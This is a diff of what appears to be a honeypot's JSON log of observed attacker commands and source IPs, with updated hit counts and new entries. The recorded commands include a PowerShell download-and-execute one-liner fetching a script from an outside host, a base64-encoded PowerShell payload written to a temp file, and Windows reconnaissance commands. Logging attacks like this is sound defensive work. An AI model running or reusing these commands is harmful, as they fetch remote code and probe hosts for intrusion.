@@ -4763,7 +4763,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 112,
+      "times_seen": 116,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-24",
@@ -48951,6 +48951,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo JEVycm9yQWN0aW9uUHJlZmVyZW5jZT0nU2lsZW50bHlDb250aW51ZScKJHJxPVtjaGFyXTB4MjAxRDskbHE9W2NoYXJdMHgyMDFDCmZ1bmN0aW9uIE5QKCR2YiwkYywkcGcpewokaD1AKCc6JyskcnErJywxKScsJyNJZiBQPTAnLCdFbmQgU3ViJywnU2hhcmVkIFN1YiBOZXcnKTskdD1AKCdFbmQgU3ViJywnU3ViIFIoX19jdHJsKScsJyNDb25zdCBQPTEnLCcjRW5kSWYnKQokcz0oKCRoKygkdmIgLXNwbGl0ICJgbiIpKyR0KXwle1t1cmldOjpFc2NhcGVEYXRhU3RyaW5nKCRfKX0pIC1qb2luICclRTIlODAlQTgnCicvKFgoQSkpLycrJHMrIiVFMiU4MCVBOCciK1tndWlkXTo6TmV3R3VpZCgpLlRvU3RyaW5nKCdOJykuU3Vic3RyaW5nKDAsNikrKCcvLi4uJyo4KSsnL1dpbmRvd3MvV2luU3hTLycrJGMrJy8nKyRwZysnLycrKCdzJyo0MikrJy8uLj8nICsoJ1wuLicgKiAxNCkgKyc/eCcKfQpmdW5jdGlvbiBSSCgkaXAsJHB0LCRwYSwkY2gsJGNtLCRtcywkZXh0cmFIKXsKdHJ5eyRjPU5ldy1PYmplY3QgTmV0LlNvY2tldHMuVGNwQ2xpZW50OyRhPSRjLkJlZ2luQ29ubmVjdCgkaXAsJHB0LCRudWxsLCRudWxsKTtpZigtbm90ICRhLkFzeW5jV2FpdEhhbmRsZS5XYWl0T25lKCRtcywkZmFsc2UpKXskYy5DbG9zZSgpO3JldHVybiAnJ30KJGMuRW5kQ29ubmVjdCgkYSk7JGMuUmVjZWl2ZVRpbWVvdXQ9JG1zOyRzPSRjLkdldFN0cmVhbSgpCiRwcm90bz1pZigkcHQgLWluIEAoNDQzLDg0NDMpKXsnaHR0cHM6Ly8nfWVsc2V7J2h0dHA6Ly8nfQojIE5vdGU6IHJhdyBUY3BDbGllbnQgd2l0aG91dCBTU0wgdG8gNDQzIHdvbid0IHNwZWFrIFRMUyAtPiBmb3IgNDQzIHNlbmQgSFRUUFMgdmlhIFdlYkNsaWVudC9IdHRwV2ViUmVxdWVzdCB3aXRoIHJhdyBwYXRoIHByZXNlcnZlZD8gVXNlIHJhdyBUQ1Agb25seSBmb3Igbm9uLVNTTCBwb3J0cyAoODAsODA4MCw4MDgxLDgwMDAsODA5MCw5MDAwKQppZigkcHQgLWluIEAoNDQzLDg0NDMpKXskYy5DbG9zZSgpO3JldHVybiAnU0tJUF9UTFMnfQokcj0iR0VUICRwYSBIVFRQLzEuMWByYG5Ib3N0OiAkaXBgcmBuVXNlci1BZ2VudDogTW96aWxsYS81LjBgcmBuQWNjZXB0OiAqLypgcmBuQ29ubmVjdGlvbjogY2xvc2VgcmBuIgppZigkY2gpeyRyKz0iWC1DaDogJGNoYHJgbiJ9O2lmKCRjbSl7JHIrPSJYLUNtZDogJGNtYHJgbiJ9O2lmKCRleHRyYUgpeyRyKz0kZXh0cmFIfQok \u003e %TEMP%\\ps_af6e044a.b64 \u0026 echo",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo U=%USERDOMAIN% H=%COMPUTERNAME%",
       "category": "other",
       "times_seen": 1,
@@ -49398,6 +49407,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" \u0026 forfiles /p C:\\Windows\\System32 /m ntdll.dll /c \"cmd /c echo @fdate\"",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" \u0026 powershell -NoProfile -c \"$(Get-Item C:\\\\Windows\\\\System32\\\\ntoskrnl.exe).LastWriteTime.ToString(\\\"yyyy-MM-dd\\\")\"",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
       "answered_by": "canned"
     },
     {
@@ -51253,7 +51280,7 @@
       "ip": "103.211.110.10",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-24",
-      "requests": 45,
+      "requests": 49,
       "kind": "exploit",
       "source": "observed"
     },
@@ -51678,7 +51705,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-24",
-      "requests": 5023,
+      "requests": 5106,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -54889,7 +54916,7 @@
       "ip": "211.37.175.23",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
-      "requests": 468,
+      "requests": 485,
       "kind": "exploit",
       "user_agents": [
         "curl/8.5.0"
@@ -56788,7 +56815,7 @@
       "ip": "95.214.181.8",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
-      "requests": 290,
+      "requests": 291,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
